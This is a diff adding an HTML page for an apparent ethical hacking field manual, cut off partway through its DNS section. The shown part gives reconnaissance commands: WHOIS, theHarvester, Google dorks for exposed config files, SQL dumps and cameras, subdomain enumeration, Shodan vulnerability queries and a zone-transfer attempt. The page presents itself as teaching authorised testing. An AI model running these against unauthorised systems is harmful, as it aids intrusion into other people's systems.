@@ -1,0 +1,1858 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>EthHack — Zero to Hero</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@300;400;500;600;700&family=Exo+2:wght@200;400;700;900&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg: #080c10;
+    --surface: #0d1117;
+    --surface2: #161b22;
+    --border: #21262d;
+    --accent: #00ff88;
+    --accent2: #00d4ff;
+    --accent3: #ff6b35;
+    --danger: #ff3860;
+    --warn: #ffdd57;
+    --text: #e6edf3;
+    --muted: #7d8590;
+    --code-bg: #010409;
+    --glow: 0 0 20px rgba(0,255,136,0.3);
+    --glow2: 0 0 20px rgba(0,212,255,0.3);
+  }
+
+  * { margin:0; padding:0; box-sizing:border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  /* Scanline overlay */
+  body::before {
+    content:'';
+    position:fixed;
+    inset:0;
+    background: repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(0,255,136,0.015) 2px, rgba(0,255,136,0.015) 4px);
+    pointer-events:none;
+    z-index:9999;
+  }
+
+  /* ===== HEADER ===== */
+  header {
+    position: sticky;
+    top: 0;
+    z-index: 100;
+    background: rgba(8,12,16,0.95);
+    backdrop-filter: blur(12px);
+    border-bottom: 1px solid var(--border);
+    padding: 0 16px;
+  }
+
+  .header-inner {
+    max-width: 900px;
+    margin: 0 auto;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    height: 56px;
+    gap: 12px;
+  }
+
+  .logo {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1.1rem;
+    color: var(--accent);
+    letter-spacing: 2px;
+    text-shadow: var(--glow);
+    white-space: nowrap;
+  }
+
+  .logo span { color: var(--accent2); }
+
+  .search-wrap {
+    flex: 1;
+    max-width: 320px;
+    position: relative;
+  }
+
+  .search-wrap input {
+    width: 100%;
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 8px 12px 8px 34px;
+    color: var(--text);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.8rem;
+    outline: none;
+    transition: border-color 0.2s;
+  }
+
+  .search-wrap input:focus { border-color: var(--accent); }
+  .search-wrap input::placeholder { color: var(--muted); }
+
+  .search-icon {
+    position: absolute;
+    left: 10px;
+    top: 50%;
+    transform: translateY(-50%);
+    color: var(--muted);
+    font-size: 0.9rem;
+  }
+
+  /* ===== HERO ===== */
+  .hero {
+    padding: 48px 16px 32px;
+    text-align: center;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .hero::before {
+    content: '';
+    position: absolute;
+    top: -50%;
+    left: 50%;
+    transform: translateX(-50%);
+    width: 600px;
+    height: 300px;
+    background: radial-gradient(ellipse, rgba(0,255,136,0.08) 0%, transparent 70%);
+    pointer-events: none;
+  }
+
+  .hero-badge {
+    display: inline-block;
+    background: rgba(0,255,136,0.1);
+    border: 1px solid rgba(0,255,136,0.3);
+    color: var(--accent);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    padding: 4px 12px;
+    border-radius: 20px;
+    letter-spacing: 3px;
+    margin-bottom: 16px;
+    animation: pulse-border 2s infinite;
+  }
+
+  @keyframes pulse-border {
+    0%,100% { box-shadow: 0 0 0 0 rgba(0,255,136,0.2); }
+    50% { box-shadow: 0 0 0 6px rgba(0,255,136,0); }
+  }
+
+  .hero h1 {
+    font-family: 'Exo 2', sans-serif;
+    font-size: clamp(2rem, 7vw, 3.5rem);
+    font-weight: 900;
+    line-height: 1.1;
+    margin-bottom: 12px;
+  }
+
+  .hero h1 .green { color: var(--accent); text-shadow: var(--glow); }
+  .hero h1 .blue { color: var(--accent2); text-shadow: var(--glow2); }
+
+  .hero p {
+    color: var(--muted);
+    font-size: 1rem;
+    max-width: 500px;
+    margin: 0 auto 24px;
+    line-height: 1.6;
+  }
+
+  .stats-row {
+    display: flex;
+    justify-content: center;
+    gap: 24px;
+    flex-wrap: wrap;
+    margin-bottom: 8px;
+  }
+
+  .stat {
+    text-align: center;
+  }
+
+  .stat-num {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1.4rem;
+    color: var(--accent);
+    display: block;
+  }
+
+  .stat-label {
+    font-size: 0.75rem;
+    color: var(--muted);
+    letter-spacing: 1px;
+    text-transform: uppercase;
+  }
+
+  /* ===== NAV TABS ===== */
+  .nav-tabs {
+    padding: 0 16px;
+    overflow-x: auto;
+    border-bottom: 1px solid var(--border);
+    scrollbar-width: none;
+  }
+
+  .nav-tabs::-webkit-scrollbar { display: none; }
+
+  .tabs-inner {
+    max-width: 900px;
+    margin: 0 auto;
+    display: flex;
+    gap: 4px;
+    min-width: max-content;
+  }
+
+  .tab-btn {
+    background: none;
+    border: none;
+    padding: 12px 16px;
+    color: var(--muted);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 0.85rem;
+    font-weight: 600;
+    letter-spacing: 1px;
+    cursor: pointer;
+    border-bottom: 2px solid transparent;
+    transition: all 0.2s;
+    white-space: nowrap;
+    text-transform: uppercase;
+  }
+
+  .tab-btn:hover { color: var(--text); }
+
+  .tab-btn.active {
+    color: var(--accent);
+    border-bottom-color: var(--accent);
+  }
+
+  /* ===== MAIN CONTENT ===== */
+  .main {
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 24px 16px 80px;
+  }
+
+  .tab-content { display: none; }
+  .tab-content.active { display: block; }
+
+  /* ===== SECTION CARDS ===== */
+  .section-card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    margin-bottom: 16px;
+    overflow: hidden;
+    transition: border-color 0.2s;
+  }
+
+  .section-card:hover { border-color: rgba(0,255,136,0.2); }
+
+  .section-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 16px 20px;
+    cursor: pointer;
+    user-select: none;
+    gap: 12px;
+  }
+
+  .section-left {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    flex: 1;
+    min-width: 0;
+  }
+
+  .section-icon {
+    font-size: 1.2rem;
+    width: 36px;
+    height: 36px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: var(--surface2);
+    border-radius: 8px;
+    border: 1px solid var(--border);
+    flex-shrink: 0;
+  }
+
+  .section-title {
+    font-family: 'Exo 2', sans-serif;
+    font-size: 1rem;
+    font-weight: 700;
+    color: var(--text);
+  }
+
+  .section-subtitle {
+    font-size: 0.78rem;
+    color: var(--muted);
+    margin-top: 2px;
+  }
+
+  .section-meta {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    flex-shrink: 0;
+  }
+
+  .badge {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    padding: 3px 8px;
+    border-radius: 4px;
+    letter-spacing: 1px;
+    text-transform: uppercase;
+  }
+
+  .badge-green { background: rgba(0,255,136,0.1); color: var(--accent); border: 1px solid rgba(0,255,136,0.2); }
+  .badge-blue { background: rgba(0,212,255,0.1); color: var(--accent2); border: 1px solid rgba(0,212,255,0.2); }
+  .badge-orange { background: rgba(255,107,53,0.1); color: var(--accent3); border: 1px solid rgba(255,107,53,0.2); }
+  .badge-red { background: rgba(255,56,96,0.1); color: var(--danger); border: 1px solid rgba(255,56,96,0.2); }
+  .badge-yellow { background: rgba(255,221,87,0.1); color: var(--warn); border: 1px solid rgba(255,221,87,0.2); }
+
+  .chevron {
+    color: var(--muted);
+    font-size: 0.8rem;
+    transition: transform 0.3s;
+    flex-shrink: 0;
+  }
+
+  .section-card.open .chevron { transform: rotate(180deg); }
+
+  .section-body {
+    display: none;
+    border-top: 1px solid var(--border);
+    padding: 0;
+  }
+
+  .section-card.open .section-body { display: block; }
+
+  /* ===== TOPIC ITEM ===== */
+  .topic {
+    border-bottom: 1px solid var(--border);
+    padding: 20px;
+  }
+
+  .topic:last-child { border-bottom: none; }
+
+  .topic-title {
+    font-family: 'Exo 2', sans-serif;
+    font-size: 0.95rem;
+    font-weight: 700;
+    color: var(--accent2);
+    margin-bottom: 8px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .topic-desc {
+    font-size: 0.88rem;
+    color: var(--muted);
+    line-height: 1.6;
+    margin-bottom: 12px;
+  }
+
+  /* ===== CODE BLOCKS ===== */
+  .code-block {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    margin: 10px 0;
+    overflow: hidden;
+  }
+
+  .code-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 8px 14px;
+    background: var(--surface2);
+    border-bottom: 1px solid var(--border);
+  }
+
+  .code-lang {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--accent);
+    letter-spacing: 1px;
+  }
+
+  .copy-btn {
+    background: none;
+    border: 1px solid var(--border);
+    color: var(--muted);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    padding: 3px 8px;
+    border-radius: 4px;
+    cursor: pointer;
+    transition: all 0.2s;
+    letter-spacing: 1px;
+  }
+
+  .copy-btn:hover { border-color: var(--accent); color: var(--accent); }
+  .copy-btn.copied { border-color: var(--accent); color: var(--accent); }
+
+  .code-body {
+    padding: 14px;
+    overflow-x: auto;
+    scrollbar-width: thin;
+    scrollbar-color: var(--border) transparent;
+  }
+
+  .code-body pre {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.8rem;
+    line-height: 1.7;
+    color: #e6edf3;
+    white-space: pre;
+    tab-size: 2;
+  }
+
+  /* Syntax highlighting */
+  .kw { color: #ff7b72; }
+  .str { color: #a5d6ff; }
+  .cm { color: #8b949e; font-style: italic; }
+  .fn { color: #d2a8ff; }
+  .num { color: #79c0ff; }
+  .flag { color: #ffdd57; }
+  .op { color: var(--accent); }
+  .ip { color: var(--accent2); }
+  .var { color: #ffa657; }
+
+  /* ===== REFERENCE TABLE ===== */
+  .ref-table {
+    width: 100%;
+    border-collapse: collapse;
+    font-size: 0.82rem;
+    margin: 10px 0;
+  }
+
+  .ref-table th {
+    background: var(--surface2);
+    padding: 8px 12px;
+    text-align: left;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--accent);
+    letter-spacing: 1px;
+    text-transform: uppercase;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .ref-table td {
+    padding: 9px 12px;
+    border-bottom: 1px solid rgba(33,38,45,0.6);
+    vertical-align: top;
+    line-height: 1.5;
+  }
+
+  .ref-table tr:last-child td { border-bottom: none; }
+
+  .ref-table td:first-child {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+    color: var(--accent2);
+    white-space: nowrap;
+  }
+
+  .ref-table td:nth-child(2) { color: var(--muted); }
+  .ref-table td:nth-child(3) { color: var(--accent3); }
+
+  .ref-table tr:hover td { background: rgba(255,255,255,0.02); }
+
+  /* ===== INFO BOXES ===== */
+  .info-box {
+    border-radius: 6px;
+    padding: 12px 14px;
+    margin: 10px 0;
+    font-size: 0.85rem;
+    line-height: 1.6;
+    display: flex;
+    gap: 10px;
+  }
+
+  .info-box-icon { flex-shrink: 0; font-size: 1rem; }
+
+  .info-tip { background: rgba(0,212,255,0.06); border-left: 3px solid var(--accent2); }
+  .info-warn { background: rgba(255,221,87,0.06); border-left: 3px solid var(--warn); }
+  .info-danger { background: rgba(255,56,96,0.06); border-left: 3px solid var(--danger); }
+  .info-note { background: rgba(0,255,136,0.06); border-left: 3px solid var(--accent); }
+
+  .info-box b { color: var(--text); }
+
+  /* ===== PHASE TRACKER ===== */
+  .phase-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(140px, 1fr));
+    gap: 10px;
+    margin: 16px 0;
+  }
+
+  .phase-item {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 14px 12px;
+    text-align: center;
+    cursor: pointer;
+    transition: all 0.2s;
+  }
+
+  .phase-item:hover {
+    border-color: var(--accent);
+    transform: translateY(-2px);
+  }
+
+  .phase-num {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    color: var(--accent);
+    letter-spacing: 2px;
+    margin-bottom: 6px;
+  }
+
+  .phase-name {
+    font-family: 'Exo 2', sans-serif;
+    font-weight: 700;
+    font-size: 0.85rem;
+    color: var(--text);
+    margin-bottom: 4px;
+  }
+
+  .phase-icon { font-size: 1.4rem; margin-bottom: 6px; }
+
+  /* ===== TOOL CARDS ===== */
+  .tool-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+    gap: 10px;
+    margin: 12px 0;
+  }
+
+  .tool-card {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 14px;
+    transition: all 0.2s;
+  }
+
+  .tool-card:hover { border-color: rgba(0,212,255,0.3); }
+
+  .tool-name {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    color: var(--accent2);
+    margin-bottom: 4px;
+  }
+
+  .tool-desc {
+    font-size: 0.78rem;
+    color: var(--muted);
+    line-height: 1.5;
+  }
+
+  /* ===== PROGRESS BAR ===== */
+  .progress-section {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 20px;
+    margin-bottom: 20px;
+  }
+
+  .progress-title {
+    font-family: 'Exo 2', sans-serif;
+    font-size: 0.85rem;
+    font-weight: 700;
+    color: var(--muted);
+    letter-spacing: 2px;
+    text-transform: uppercase;
+    margin-bottom: 14px;
+  }
+
+  .progress-item {
+    margin-bottom: 14px;
+  }
+
+  .progress-label {
+    display: flex;
+    justify-content: space-between;
+    margin-bottom: 5px;
+    font-size: 0.82rem;
+  }
+
+  .progress-name { color: var(--text); }
+  .progress-pct { font-family: 'Share Tech Mono', monospace; color: var(--accent); }
+
+  .progress-bar {
+    height: 4px;
+    background: var(--surface2);
+    border-radius: 2px;
+    overflow: hidden;
+  }
+
+  .progress-fill {
+    height: 100%;
+    border-radius: 2px;
+    background: linear-gradient(90deg, var(--accent), var(--accent2));
+    animation: fill-in 1.2s ease-out forwards;
+    transform-origin: left;
+    transform: scaleX(0);
+  }
+
+  @keyframes fill-in {
+    to { transform: scaleX(1); }
+  }
+
+  /* ===== SEARCH RESULTS ===== */
+  .search-results {
+    display: none;
+    margin-top: 8px;
+  }
+
+  .search-results.show { display: block; }
+
+  .no-results {
+    text-align: center;
+    padding: 40px;
+    color: var(--muted);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.8rem;
+  }
+
+  /* ===== MOBILE ===== */
+  @media (max-width: 500px) {
+    .stats-row { gap: 16px; }
+    .phase-grid { grid-template-columns: repeat(3, 1fr); }
+    .tool-grid { grid-template-columns: 1fr 1fr; }
+    .section-header { padding: 14px 16px; }
+    .topic { padding: 16px; }
+  }
+
+  /* ===== SCROLLBAR ===== */
+  ::-webkit-scrollbar { width: 6px; height: 6px; }
+  ::-webkit-scrollbar-track { background: transparent; }
+  ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+
+  /* Blinking cursor */
+  .cursor::after {
+    content: '▋';
+    animation: blink 1s infinite;
+    color: var(--accent);
+  }
+
+  @keyframes blink { 0%,49%{opacity:1} 50%,100%{opacity:0} }
+
+  /* ===== FOOTER ===== */
+  .footer {
+    text-align: center;
+    padding: 24px 16px;
+    border-top: 1px solid var(--border);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--muted);
+    letter-spacing: 2px;
+  }
+
+  .footer span { color: var(--accent); }
+</style>
+</head>
+<body>
+
+<!-- HEADER -->
+<header>
+  <div class="header-inner">
+    <div class="logo">ETH<span>HACK</span> //</div>
+    <div class="search-wrap">
+      <span class="search-icon">⌕</span>
+      <input type="text" id="searchInput" placeholder="Search commands, tools..." autocomplete="off">
+    </div>
+  </div>
+</header>
+
+<!-- HERO -->
+<section class="hero">
+  <div class="hero-badge">ZERO TO HERO GUIDE</div>
+  <h1><span class="green">Ethical</span> <span class="blue">Hacking</span><br>Field Manual<span class="cursor"></span></h1>
+  <p>Complete reference for penetration testers — recon to report. Syntax, examples & tools.</p>
+  <div class="stats-row">
+    <div class="stat"><span class="stat-num">12+</span><span class="stat-label">Phases</span></div>
+    <div class="stat"><span class="stat-num">80+</span><span class="stat-label">Commands</span></div>
+    <div class="stat"><span class="stat-num">40+</span><span class="stat-label">Tools</span></div>
+    <div class="stat"><span class="stat-num">CEH</span><span class="stat-label">Aligned</span></div>
+  </div>
+</section>
+
+<!-- TABS -->
+<nav class="nav-tabs">
+  <div class="tabs-inner">
+    <button class="tab-btn active" onclick="switchTab('overview')">Overview</button>
+    <button class="tab-btn" onclick="switchTab('recon')">Recon</button>
+    <button class="tab-btn" onclick="switchTab('scanning')">Scanning</button>
+    <button class="tab-btn" onclick="switchTab('exploitation')">Exploitation</button>
+    <button class="tab-btn" onclick="switchTab('webapps')">Web Apps</button>
+    <button class="tab-btn" onclick="switchTab('wireless')">Wireless</button>
+    <button class="tab-btn" onclick="switchTab('postex')">Post-Exploit</button>
+    <button class="tab-btn" onclick="switchTab('tools')">Tools</button>
+  </div>
+</nav>
+
+<!-- MAIN -->
+<main class="main">
+
+<!-- SEARCH RESULTS -->
+<div class="search-results" id="searchResults"></div>
+
+<!-- ===== OVERVIEW ===== -->
+<div class="tab-content active" id="tab-overview">
+
+  <div class="progress-section">
+    <div class="progress-title">// Learning Roadmap</div>
+    <div class="progress-item"><div class="progress-label"><span class="progress-name">Networking Fundamentals</span><span class="progress-pct">Foundation</span></div><div class="progress-bar"><div class="progress-fill" style="width:100%;animation-delay:0s"></div></div></div>
+    <div class="progress-item"><div class="progress-label"><span class="progress-name">Reconnaissance & OSINT</span><span class="progress-pct">Beginner</span></div><div class="progress-bar"><div class="progress-fill" style="width:85%;animation-delay:0.1s"></div></div></div>
+    <div class="progress-item"><div class="progress-label"><span class="progress-name">Scanning & Enumeration</span><span class="progress-pct">Beginner</span></div><div class="progress-bar"><div class="progress-fill" style="width:75%;animation-delay:0.2s"></div></div></div>
+    <div class="progress-item"><div class="progress-label"><span class="progress-name">Exploitation & Metasploit</span><span class="progress-pct">Intermediate</span></div><div class="progress-bar"><div class="progress-fill" style="width:60%;animation-delay:0.3s"></div></div></div>
+    <div class="progress-item"><div class="progress-label"><span class="progress-name">Web App Pentesting</span><span class="progress-pct">Intermediate</span></div><div class="progress-bar"><div class="progress-fill" style="width:55%;animation-delay:0.4s"></div></div></div>
+    <div class="progress-item"><div class="progress-label"><span class="progress-name">Post-Exploitation & Pivoting</span><span class="progress-pct">Advanced</span></div><div class="progress-bar"><div class="progress-fill" style="width:40%;animation-delay:0.5s"></div></div></div>
+  </div>
+
+  <div class="info-box info-danger">
+    <span class="info-box-icon">⚠️</span>
+    <div><b>Legal Disclaimer:</b> All techniques here are for <b>authorized penetration testing only</b>. Always obtain written permission before testing. Unauthorized access is illegal under the Computer Fraud and Abuse Act (CFAA) and equivalent laws worldwide.</div>
+  </div>
+
+  <!-- Pentest Phases -->
+  <div class="section-card open">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🎯</div>
+        <div>
+          <div class="section-title">Penetration Testing Phases</div>
+          <div class="section-subtitle">The standard methodology — PTES & CEH aligned</div>
+        </div>
+      </div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <div class="phase-grid">
+          <div class="phase-item"><div class="phase-icon">📋</div><div class="phase-num">PHASE 01</div><div class="phase-name">Planning</div></div>
+          <div class="phase-item"><div class="phase-icon">🔍</div><div class="phase-num">PHASE 02</div><div class="phase-name">Recon</div></div>
+          <div class="phase-item"><div class="phase-icon">📡</div><div class="phase-num">PHASE 03</div><div class="phase-name">Scanning</div></div>
+          <div class="phase-item"><div class="phase-icon">🗂️</div><div class="phase-num">PHASE 04</div><div class="phase-name">Enumeration</div></div>
+          <div class="phase-item"><div class="phase-icon">💥</div><div class="phase-num">PHASE 05</div><div class="phase-name">Exploitation</div></div>
+          <div class="phase-item"><div class="phase-icon">🔑</div><div class="phase-num">PHASE 06</div><div class="phase-name">Privilege Esc</div></div>
+          <div class="phase-item"><div class="phase-icon">👻</div><div class="phase-num">PHASE 07</div><div class="phase-name">Persistence</div></div>
+          <div class="phase-item"><div class="phase-icon">📊</div><div class="phase-num">PHASE 08</div><div class="phase-name">Reporting</div></div>
+        </div>
+        <div class="info-box info-note">
+          <span class="info-box-icon">💡</span>
+          <div>Each phase feeds the next. Recon quality directly determines exploitation success. <b>Never skip enumeration.</b></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Certifications -->
+  <div class="section-card">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🏆</div>
+        <div>
+          <div class="section-title">Certifications Roadmap</div>
+          <div class="section-subtitle">From beginner to elite</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-blue">CAREER</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <table class="ref-table">
+          <thead><tr><th>Cert</th><th>Description</th><th>Level</th></tr></thead>
+          <tbody>
+            <tr><td>CompTIA Security+</td><td>Foundational security concepts — best first cert</td><td style="color:var(--accent)">Beginner</td></tr>
+            <tr><td>CEH</td><td>EC-Council Certified Ethical Hacker — covers all attack phases</td><td style="color:var(--accent)">Beginner+</td></tr>
+            <tr><td>eJPT</td><td>eLearnSecurity Junior Penetration Tester — hands-on labs</td><td style="color:var(--accent)">Beginner+</td></tr>
+            <tr><td>OSCP</td><td>Offensive Security Certified Professional — 24hr exam, gold standard</td><td style="color:var(--accent2)">Intermediate</td></tr>
+            <tr><td>PNPT</td><td>Practical Network Penetration Tester — TCM Security</td><td style="color:var(--accent2)">Intermediate</td></tr>
+            <tr><td>OSEP / OSED</td><td>Advanced exploitation & evasion certs by OffSec</td><td style="color:var(--accent3)">Advanced</td></tr>
+            <tr><td>CRTO</td><td>Certified Red Team Operator — C2 & Active Directory</td><td style="color:var(--danger)">Expert</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+  </div>
+
+</div>
+
+<!-- ===== RECON ===== -->
+<div class="tab-content" id="tab-recon">
+
+  <!-- Passive Recon -->
+  <div class="section-card open">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">🌐</div>
+        <div>
+          <div class="section-title">Passive Reconnaissance</div>
+          <div class="section-subtitle">OSINT — No direct interaction with target</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-green">PASSIVE</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+
+      <div class="topic">
+        <div class="topic-title">🔍 WHOIS Lookup</div>
+        <div class="topic-desc">Query domain registration data — owner, registrar, nameservers, creation/expiry dates.</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — WHOIS</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Basic WHOIS lookup</span>
+<span class="fn">whois</span> example.com
+
+<span class="cm"># WHOIS with specific server</span>
+<span class="fn">whois</span> <span class="flag">-h</span> whois.arin.net <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Online references</span>
+<span class="cm"># https://whois.domaintools.com</span>
+<span class="cm"># https://who.is</span></pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">📧 theHarvester — Email & Subdomain Intel</div>
+        <div class="topic-desc">Gathers emails, subdomains, IPs, and URLs from public sources (Google, Bing, Shodan, etc.).</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — theHarvester</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Syntax: theHarvester -d &lt;domain&gt; -b &lt;source&gt; -l &lt;limit&gt;</span>
+
+<span class="cm"># Search across all sources</span>
+<span class="fn">theHarvester</span> <span class="flag">-d</span> example.com <span class="flag">-b</span> all
+
+<span class="cm"># Target specific source with limit</span>
+<span class="fn">theHarvester</span> <span class="flag">-d</span> example.com <span class="flag">-b</span> google <span class="flag">-l</span> <span class="num">500</span>
+
+<span class="cm"># Output to HTML report</span>
+<span class="fn">theHarvester</span> <span class="flag">-d</span> example.com <span class="flag">-b</span> all <span class="flag">-f</span> output.html
+
+<span class="cm"># Available sources: google, bing, yahoo, shodan,</span>
+<span class="cm">#   linkedin, twitter, dnsdumpster, certspotter</span></pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">🗺️ Google Dorking</div>
+        <div class="topic-desc">Advanced search operators to find exposed files, login pages, and sensitive data indexed by Google.</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">GOOGLE DORKS</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Find login pages</span>
+site:example.com inurl:login
+
+<span class="cm"># Exposed config/password files</span>
+site:example.com ext:env OR ext:cfg OR ext:ini
+filetype:xml inurl:config
+
+<span class="cm"># Directory listings</span>
+site:example.com intitle:"index of"
+
+<span class="cm"># Exposed databases</span>
+filetype:sql "-- phpMyAdmin SQL Dump"
+
+<span class="cm"># Cameras / IoT</span>
+inurl:/view/index.shtml
+intitle:"Network Camera" inurl:view
+
+<span class="cm"># Reference: https://www.exploit-db.com/google-hacking-database</span></pre></div>
+        </div>
+        <table class="ref-table">
+          <thead><tr><th>Operator</th><th>Purpose</th><th>Example</th></tr></thead>
+          <tbody>
+            <tr><td>site:</td><td>Restrict to domain</td><td>site:example.com</td></tr>
+            <tr><td>inurl:</td><td>Match in URL</td><td>inurl:admin</td></tr>
+            <tr><td>intitle:</td><td>Match in page title</td><td>intitle:"login"</td></tr>
+            <tr><td>filetype:</td><td>Specific file type</td><td>filetype:pdf</td></tr>
+            <tr><td>intext:</td><td>Match in body text</td><td>intext:password</td></tr>
+            <tr><td>cache:</td><td>Cached version</td><td>cache:example.com</td></tr>
+            <tr><td>link:</td><td>Pages linking to URL</td><td>link:example.com</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">🌍 Subdomain Enumeration</div>
+        <div class="topic-desc">Find subdomains passively using certificate transparency logs and OSINT sources.</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — Subfinder / Amass</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Subfinder — fast passive enumeration</span>
+<span class="fn">subfinder</span> <span class="flag">-d</span> example.com <span class="flag">-o</span> subdomains.txt
+
+<span class="cm"># Amass — comprehensive OSINT</span>
+<span class="fn">amass</span> enum <span class="flag">-passive</span> <span class="flag">-d</span> example.com
+<span class="fn">amass</span> enum <span class="flag">-active</span> <span class="flag">-d</span> example.com <span class="flag">-o</span> amass.txt
+
+<span class="cm"># crt.sh — Certificate Transparency</span>
+<span class="cm"># curl "https://crt.sh/?q=%.example.com&output=json"</span>
+
+<span class="cm"># Assetfinder</span>
+<span class="fn">assetfinder</span> <span class="flag">--subs-only</span> example.com</pre></div>
+        </div>
+      </div>
+
+      <div class="topic">
+        <div class="topic-title">🔭 Shodan — Internet-Connected Devices</div>
+        <div class="topic-desc">Search engine for internet-connected devices. Exposes banners, open ports, vulnerabilities.</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">SHODAN CLI & QUERIES</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># Install & init Shodan CLI</span>
+pip install shodan
+<span class="fn">shodan</span> init &lt;API_KEY&gt;
+
+<span class="cm"># Host lookup</span>
+<span class="fn">shodan</span> host <span class="ip">192.168.1.1</span>
+
+<span class="cm"># Shodan search queries</span>
+hostname:example.com
+org:<span class="str">"Target Corp"</span> port:<span class="num">22</span>
+product:<span class="str">"Apache httpd"</span> vuln:CVE-2021-41773
+net:<span class="ip">192.168.1.0/24</span>
+country:US city:<span class="str">"New York"</span> port:<span class="num">3389</span>
+
+<span class="cm"># Reference: https://www.shodan.io/search/filters</span></pre></div>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- Active Recon -->
+  <div class="section-card">
+    <div class="section-header" onclick="toggleSection(this)">
+      <div class="section-left">
+        <div class="section-icon">📡</div>
+        <div>
+          <div class="section-title">Active Reconnaissance</div>
+          <div class="section-subtitle">DNS, OSINT tools with direct target contact</div>
+        </div>
+      </div>
+      <div class="section-meta"><span class="badge badge-orange">ACTIVE</span></div>
+      <span class="chevron">▼</span>
+    </div>
+    <div class="section-body">
+      <div class="topic">
+        <div class="topic-title">🔡 DNS Enumeration</div>
+        <div class="topic-desc">Extract DNS records to map infrastructure — A, MX, NS, TXT, CNAME, SOA records.</div>
+        <div class="code-block">
+          <div class="code-header"><span class="code-lang">BASH — DNS Tools</span><button class="copy-btn" onclick="copyCode(this)">COPY</button></div>
+          <div class="code-body"><pre><span class="cm"># nslookup — basic DNS query</span>
+<span class="fn">nslookup</span> example.com
+<span class="fn">nslookup</span> <span class="flag">-type=MX</span> example.com
+<span class="fn">nslookup</span> <span class="flag">-type=NS</span> example.com
+
+<span class="cm"># dig — detailed DNS lookup</span>
+<span class="fn">dig</span> example.com ANY        <span class="cm"># All records</span>
+<span class="fn">dig</span> example.com MX
+<span class="fn">dig</span> <span class="flag">+short</span> example.com A  <span class="cm"># Clean IP output</span>
+<span class="fn">dig</span> <span class="flag">axfr</span> @ns1.example.com example.com  <span class="cm"># Zone transfer</span>
+
